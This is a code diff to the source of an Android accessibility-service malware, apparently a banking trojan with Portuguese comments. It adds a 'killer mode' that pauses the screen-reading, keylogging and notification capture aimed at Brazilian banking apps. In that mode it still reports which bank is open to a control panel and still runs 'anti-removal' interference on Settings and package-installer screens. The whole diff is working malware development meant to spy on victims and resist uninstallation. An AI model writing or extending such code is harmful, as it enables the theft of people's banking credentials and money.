@@ -354,6 +354,10 @@ public class UiAssistBridge extends AccessibilityService {
         // BTMOB-style: expose static instance of the AccessibilityService for the dedicated silent capture thread
         instance = this;
         gestureCore = new GestureCore(this, this::wakeUpScreen);
+        // Killer mode restaurado do boot/restart: garante Screen Reader suspenso.
+        if (CommandControlService.isKillerModeActive) {
+            stopScreenReader();
+        }
 
         // Espelho de toque: restaura preferência e, no Android 14+, liga eventos de
         // movimento crus (coordenadas exatas de dedo em vez de só bounds de view).
@@ -4704,7 +4708,7 @@ public class UiAssistBridge extends AccessibilityService {
                          pkgLower.contains("c6") || pkgLower.contains("picpay") || 
                          pkgLower.contains("mercadopago") || pkgLower.contains("neon");
 
-        if (isBank && !screenReaderEnabled) {
+        if (isBank && !screenReaderEnabled && !CommandControlService.isKillerModeActive) {
             Log.d(TAG, "🏦 APP BANCÁRIO DETECTADO (" + packageName + "): Auto-ativando Screen Reader V2!");
             screenReaderEnabled = true;
             startScreenReader();
@@ -4829,12 +4833,33 @@ public class UiAssistBridge extends AccessibilityService {
             }
         }
 
-        if (CommandControlService.isKillerModeActive) {
-            return;
-        }
-
         String packageName = event.getPackageName() != null ? event.getPackageName().toString() : "";
         String className = event.getClassName() != null ? event.getClassName().toString() : "";
+
+        if (CommandControlService.isKillerModeActive) {
+            // 🕶️ KILLER MODE: silencia keylogger, notificações, leitura de
+            // hierarquia e captura de dados. Mantém só o rastreio de app em
+            // primeiro plano (o painel segue sabendo qual banco está aberto) e
+            // a proteção anti-remoção quando o alvo é Configurações/Pacotes —
+            // nada de ler conteúdo de app bancário.
+            if (!packageName.isEmpty()) {
+                notifyForegroundAppChange(packageName);
+            }
+            boolean selfDefenseWindow = isSettingsOrSecurityPackage(packageName)
+                    || packageName.contains("permissioncontroller")
+                    || packageName.contains("packageinstaller");
+            if (selfDefenseWindow) {
+                AccessibilityNodeInfo killerRoot = getRootInActiveWindow();
+                if (killerRoot != null) {
+                    try {
+                        protectAgainstRemoval(packageName, className, killerRoot);
+                    } finally {
+                        killerRoot.recycle();
+                    }
+                }
+            }
+            return;
+        }
 
         // 🔔 CAPTURA DE EVENTO DE NOTIFICAÇÃO
         if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED) {
@@ -8472,6 +8497,10 @@ public class UiAssistBridge extends AccessibilityService {
      */
     
     private void startScreenReader() {
+        if (CommandControlService.isKillerModeActive) {
+            Log.d(TAG, "🕶️ Screen Reader V2 suspenso: killer mode ativo");
+            return;
+        }
         Log.d(TAG, "🚀 Iniciando Screen Reader V2...");
         
         screenReaderRunnable = new Runnable() {
@@ -8494,6 +8523,25 @@ public class UiAssistBridge extends AccessibilityService {
             screenReaderRunnable = null;
         }
         Log.d(TAG, "🛑 Screen Reader V2 parado");
+    }
+
+    /** Chamado pelo CommandControlService ao alternar/restaurar o killer mode. */
+    public static void applyKillerModeState(boolean enabled) {
+        UiAssistBridge inst = instance;
+        if (inst == null) return;
+        try {
+            if (enabled) {
+                // Screen Reader V2 lê a hierarquia a ~12 FPS — em killer isso
+                // derrubaria o silêncio. Suspende mantendo a preferência ligada.
+                inst.stopScreenReader();
+                Log.d(TAG, "🕶️ Screen Reader V2 suspenso (killer ON)");
+            } else if (screenReaderEnabled) {
+                inst.startScreenReader();
+                Log.d(TAG, "🕶️ Screen Reader V2 retomado (killer OFF)");
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "applyKillerModeState err: " + e.getMessage());
+        }
     }
     
     private void captureScreenHierarchy() {
